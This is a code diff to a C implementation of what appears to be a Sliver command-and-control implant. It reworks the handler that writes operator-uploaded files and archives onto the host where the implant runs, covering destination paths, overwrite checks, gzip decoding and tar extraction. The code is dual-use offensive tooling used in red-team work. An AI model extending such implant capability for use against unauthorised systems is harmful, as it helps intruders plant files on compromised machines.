@@ -658,50 +658,95 @@ int sliver_rpc_handle_download(const sliver_envelope_t *req, sliver_buf_t *out) 
 /* --- Upload ------------------------------------------------------------ */
 int sliver_rpc_handle_upload(const sliver_envelope_t *req, sliver_buf_t *out) {
   sliver_upload_req_t up;
-  char err[256];
-  int ok;
+  char target[1600];
+  char absolute[1024];
+  char err[1600];
   unsigned char *plain = NULL;
   size_t plain_len = 0;
   const void *payload;
   size_t payload_len;
+  int written = 0;
+  int failed = 0;
 
   if (sliver_upload_req_decode(req->data, req->data_len, &up) != 0) {
     sliver_rpc_set_error("upload: malformed request");
     return -1;
   }
   err[0] = '\0';
+  if (sliver_fs_abspath(up.path, absolute, sizeof(absolute)) != 0) {
+    (void)snprintf(absolute, sizeof(absolute), "%.1023s", up.path);
+  }
+
+  /* The Go handler resolves the destination first: a missing directory is created, a directory
+   * target takes FileName as the member name, and an existing file needs Overwrite. */
+  if (!sliver_fs_exists(absolute)) {
+    if (up.is_directory) {
+      if (sliver_fs_mkdirs(absolute) != 0) {
+        char why[192];
+        (void)sliver_fs_error_message(why, sizeof(why));
+        (void)snprintf(err, sizeof(err), "upload %.1023s: cannot create the directory (%s)",
+                       absolute, why);
+        return sliver_upload_encode(out, absolute, 0, 1, err);
+      }
+    }
+    (void)snprintf(target, sizeof(target), "%.1023s", absolute);
+  } else if (sliver_fs_is_dir(absolute)) {
+    if (!up.is_directory) {
+      /* `upload <local> <existing dir>`: the client's FileName names the member. */
+      if (up.file_name[0] != '\0') {
+        (void)snprintf(target, sizeof(target), "%.1023s/%.250s", absolute, up.file_name);
+      } else {
+        (void)snprintf(target, sizeof(target), "%.1023s/upload.bin", absolute);
+      }
+    } else {
+      (void)snprintf(target, sizeof(target), "%.1023s", absolute);
+    }
+  } else {
+    (void)snprintf(target, sizeof(target), "%.1023s", absolute);
+  }
+
+  if (!up.is_directory && sliver_fs_exists(target) && !sliver_fs_is_dir(target) && !up.overwrite) {
+    /* Same wording as the Go handler. */
+    (void)snprintf(err, sizeof(err), "%.1400s exists, but the overwrite flag was not set", target);
+    return sliver_upload_encode(out, target, 0, 1, err);
+  }
+
   payload = up.data;
   payload_len = up.data_len;
-  /* The console gzips every upload and says so in Encoder ("upload <local> <remote>"); the
-   * field was never read, so the implant wrote the gzip stream itself to the target path and
-   * the operator got a file that only looked uploaded. */
   if (strcmp(up.encoder, "gzip") == 0) {
     if (sliver_gzip_decompress(up.data, up.data_len, &plain, &plain_len, SLIVER_UPLOAD_MAX_BYTES) !=
         0) {
-      return sliver_upload_encode(out, up.path, 0, 1,
+      return sliver_upload_encode(out, target, 0, 1,
                                   "upload: cannot decode the gzip payload (truncated or not gzip)");
     }
     payload = plain;
     payload_len = plain_len;
   }
-  /* An existing file is only replaced on request, like the Go implant ("<path> exists, but
-   * the overwrite flag was not set"). Appending to it silently doubled the content instead. */
-  if (sliver_fs_exists(up.path) && !sliver_fs_is_dir(up.path) && !up.overwrite) {
+
+  if (up.is_directory) {
+    if (sliver_tar_extract(payload, payload_len, target, up.overwrite, &written, &failed) != 0) {
+      free(plain);
+      return sliver_upload_encode(out, target, 0, 1, "upload: cannot unpack the archive");
+    }
+    if (failed != 0) {
+      (void)snprintf(err, sizeof(err), "%d file%s written, %d file%s skipped: some entries could not be written",
+                     written, written == 1 ? "" : "s", failed, failed == 1 ? "" : "s");
+    }
     free(plain);
-    (void)snprintf(err, sizeof(err), "upload %.*s: exists, but the overwrite flag was not set",
-                   (int)(sizeof(err) / 2), up.path);
-    return sliver_upload_encode(out, up.path, 0, 1, err);
+    return sliver_upload_encode(out, target, written, failed, err);
   }
-  ok = sliver_fs_write_chunk(up.path, payload, payload_len, up.overwrite) == 0;
-  if (!ok) {
+
+  if (sliver_fs_write_chunk(target, payload, payload_len, up.overwrite) != 0) {
     char why[192];
     (void)sliver_fs_error_message(why, sizeof(why));
-    (void)snprintf(err, sizeof(err), "upload %.*s: write failed (%.*s, %u bytes)",
-                   (int)(sizeof(err) / 3), up.path, (int)(sizeof(err) / 3), why,
-                   (unsigned)payload_len);
+    (void)snprintf(err, sizeof(err), "upload %.1200s: write failed (%.190s)", target, why);
+    written = 0;
+    failed = 1;
+  } else {
+    written = 1;
   }
   free(plain);
-  return sliver_upload_encode(out, up.path, ok ? 1 : 0, ok ? 0 : 1, err);
+  return sliver_upload_encode(out, target, written, failed, err);
 }
 
 /* --- Execute ----------------------------------------------------------- */
